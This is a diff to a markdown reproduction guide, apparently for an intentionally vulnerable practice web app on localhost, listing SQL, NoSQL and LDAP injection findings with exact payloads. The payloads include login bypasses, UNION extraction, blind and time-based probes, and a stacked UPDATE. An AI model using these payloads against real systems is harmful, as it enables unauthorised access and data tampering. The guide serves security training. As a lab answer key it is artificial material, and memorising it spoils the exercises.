@@ -23,21 +23,21 @@ Complete reproduction notes for all 151 findings. Base URL: `http://127.0.0.1:87
 
 ## SQL & NoSQL Injection
 
-| Finding                                                             | Difficulty | How to reproduce                                                                |
-| ------------------------------------------------------------------- | ---------- | ------------------------------------------------------------------------------- |
-| `sqli-login-bypass` — Login as the administrator with SQL injection | Easy       | POST /api/auth/login with username "' OR 1=1--" and any password.               |
-| `sqli-union-search` — Extract a hidden row with UNION               | Medium     | GET /api/products?search=' UNION SELECT 1-- and look for the ZH-SQLI-UNION row. |
-| `sqli-blind-boolean` — Confirm a true condition blindly             | Medium     | Compare GET /api/lookup?id=1 AND 1=1 with id=1 AND 1=2.                         |
-| `sqli-error-based` — Leak the query through an error                | Easy       | POST /api/lookup with {"id":"1'"} and read the SQLite error.                    |
-| `sqli-order-by` — Sort using a subquery                             | Hard       | GET /api/products?sort=(CASE WHEN 1=1 THEN name ELSE price END).                |
-| `sqli-stacked` — Change a price with stacked statements             | Hard       | POST /api/lookup with {"id":"1; UPDATE products SET price=1 WHERE id=1;--"}.    |
-| `sqli-second-order` — Second-order SQL injection                    | Hard       | Register a nickname containing "x' UNION SELECT 1--", then open the profile.    |
-| `sqli-time-based` — Blind time-based SQL injection                  | Expert     | GET /api/lookup?id=1 AND randomblob(100000) and compare response time.          |
-| `nosql-login` — Bypass login with a NoSQL operator                  | Easy       | POST /api/nosql/login with {"username":{"$ne":null},"password":{"$ne":null}}.   |
-| `nosql-operator-search` — Return every record with $gt              | Medium     | POST /api/nosql/search with {"price":{"$gt":0}}.                                |
-| `nosql-where-rce` — Execute JavaScript in $where                    | Hard       | POST /api/nosql/search with {"$where":"this.role === 'admin'"}.                 |
-| `ldap-injection` — Enumerate users with an LDAP filter              | Medium     | GET /api/ldap?user=_)(uid=_ to widen the filter.                                |
-| `ldap-auth-bypass` — Bypass LDAP authentication                     | Hard       | POST /api/ldap/login with username _)(\|(uid=_ and any password.                |
+| Finding                                                             | Difficulty | How to reproduce                                                                                                                                     |
+| ------------------------------------------------------------------- | ---------- | ---------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `sqli-login-bypass` — Login as the administrator with SQL injection | Easy       | POST /api/auth/login with username "' OR 1=1--" and any password.                                                                                    |
+| `sqli-union-search` — Extract a hidden row with UNION               | Medium     | GET /api/products?search=' UNION SELECT 999,'zh-sqli-union','ZH-SQLI-UNION','Leaked',1,1,'Injected row','flag'-- and look for the ZH-SQLI-UNION row. |
+| `sqli-blind-boolean` — Confirm a true condition blindly             | Medium     | Compare GET /api/lookup?id=1 AND 1=1 with id=1 AND 1=2.                                                                                              |
+| `sqli-error-based` — Leak the query through an error                | Easy       | POST /api/lookup with {"id":"1'"} and read the SQLite error.                                                                                         |
+| `sqli-order-by` — Sort using a subquery                             | Hard       | GET /api/products?sort=(CASE WHEN 1=1 THEN name ELSE price END).                                                                                     |
+| `sqli-stacked` — Change a price with stacked statements             | Hard       | POST /api/lookup with {"id":"1; UPDATE products SET price=1 WHERE id=1;--"}.                                                                         |
+| `sqli-second-order` — Second-order SQL injection                    | Hard       | Register a nickname containing "x' UNION SELECT 1--", then open the profile.                                                                         |
+| `sqli-time-based` — Blind time-based SQL injection                  | Expert     | GET /api/lookup?id=1 AND randomblob(100000) and compare response time.                                                                               |
+| `nosql-login` — Bypass login with a NoSQL operator                  | Easy       | POST /api/nosql/login with {"username":{"$ne":null},"password":{"$ne":null}}.                                                                        |
+| `nosql-operator-search` — Return every record with $gt              | Medium     | POST /api/nosql/search with {"price":{"$gt":0}}.                                                                                                     |
+| `nosql-where-rce` — Execute JavaScript in $where                    | Hard       | POST /api/nosql/search with {"$where":"this.role === 'admin'"}.                                                                                      |
+| `ldap-injection` — Enumerate users with an LDAP filter              | Medium     | GET /api/ldap?user=_)(uid=_ to widen the filter.                                                                                                     |
+| `ldap-auth-bypass` — Bypass LDAP authentication                     | Hard       | POST /api/ldap/login with username _)(\|(uid=_ and any password.                                                                                     |
 
 ## Cross-Site Scripting
 
